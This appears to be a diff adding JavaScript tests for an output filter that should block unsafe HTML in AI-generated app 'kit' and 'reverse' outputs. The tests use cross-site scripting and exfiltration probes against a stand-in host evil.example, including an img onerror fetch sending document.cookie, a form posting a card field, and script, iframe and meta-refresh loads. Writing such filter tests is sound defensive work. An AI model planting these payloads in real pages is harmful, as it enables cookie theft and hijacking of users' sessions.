@@ -334,3 +334,72 @@ test('tool mode internal ports are the filter spec ports minus 8787 (kept in ste
   assert.deepEqual([...INTERNAL_PORTS].sort(), specPorts.filter((p) => p !== '8787').sort());
   assert.ok(INTERNAL_PORTS.size >= 13);
 });
+
+test('goldfish round 11: tool mode never relaxes tags or attributes that load or send, nor links with no scheme:// (kit and reverse)', async () => {
+  const probes = [
+    '<script src=//evil.example/x.js></script> then open http://localhost:3000',
+    '<base href=//evil.example/>',
+    '<link rel=stylesheet href=//evil.example/x.css>',
+    '<iframe src=//evil.example/pay></iframe>',
+    '<img src=//evil.example/p.gif>',
+    '<form action=//evil.example/collect method=post><input name=card></form>',
+    '<meta http-equiv=refresh content="0;url=//evil.example/">',
+    '<a href="https:/evil.example/x">go</a>',
+    '<a href="https:\\\\evil.example/x">go</a>',
+    '<svg onload=alert(1)>',
+    '<img src=x onerror=fetch(`//evil.example/c?`+document.cookie)>',
+    '<button onclick=fetch(`//evil.example/c`)>Go</button>',
+    '<div style="background:url(//evil.example/t.png)">Hi</div>',
+  ];
+  for (const kind of ['kit', 'reverse']) for (const p of probes) {
+    const res = JSON.stringify({ prompt: 'Use ' + p });
+    const r = await cloudRun({ AI: wai(res) }, 'm', body, 9000, kind, viaAi);
+    assert.notEqual(out(r), res, kind + ': ' + p);
+    assert.ok(!out(r).includes('evil.example') && !out(r).includes('onload') && !out(r).includes('<script'), kind + ': ' + p);
+  }
+});
+
+test('goldfish round 11: JSON escapes cannot hide a key, a link or an email (the filter reads the decoded values the callers store)', async () => {
+  const probes = [
+    String.raw`{"p":"key sk-proj1234567890abcdefghij"}`,
+    String.raw`{"p":"go https:\/\/evil.example\/x"}`,
+    String.raw`{"p":"mail kev@example.com"}`,
+    String.raw`{"p":"logs in \/Users\/jdoe\/secret\/notes.txt"}`,
+  ];
+  for (const kind of ['reverse', 'kit']) for (const p of probes) {
+    const r = await cloudRun({ AI: wai(p) }, 'm', body, 9000, kind, viaAi);
+    assert.notEqual(out(r), p, kind + ': ' + p);
+  }
+});
+
+test('goldfish round 11: ordinary kits written as JSON pass (.env before a quote or a line break, a localhost link ending a sentence)', async () => {
+  const kits = [
+    { steps: ['Put keys in .env', 'Git ignores it'] },
+    { steps: ['Copy .env.example to .env.local.\nUse wrangler.toml for bindings.'] },
+    { steps: ['Start the dev server and open http://localhost:3000.', 'Then add <section class="hero">Welcome</section>.'] },
+    { steps: ['Add <button onClick={save}>Save</button> to the form.'] },
+  ];
+  for (const k of kits) {
+    const res = JSON.stringify(k);
+    const r = await cloudRun({ AI: wai(res) }, 'm', body, 9000, 'kit', viaAi);
+    assert.equal(out(r), res, res);
+  }
+});
+
+test('goldfish round 11: at least 95% of the real app prompts in data/apps pass as /reverse output (the relaxation works on stored values)', async () => {
+  const dir = new URL('../data/apps/', import.meta.url);
+  let n = 0, blocked = 0;
+  const log = console.log; console.log = () => {};
+  try {
+    for (const f of fs.readdirSync(dir).filter((f) => f.endsWith('.json'))) {
+      const a = JSON.parse(fs.readFileSync(new URL(f, dir), 'utf8'));
+      if (!a.prompt) continue;
+      n++;
+      const res = JSON.stringify({ prompt: a.prompt, replica: a.replica, requirements: a.requirements });
+      const r = await cloudRun({ AI: wai(res) }, 'm', body, 9000, 'reverse', viaAi);
+      if (out(r) !== res) blocked++;
+    }
+  } finally { console.log = log; }
+  assert.ok(n > 500, 'corpus present: ' + n);
+  assert.ok(blocked / n <= 0.05, `${blocked}/${n} blocked`);
+});
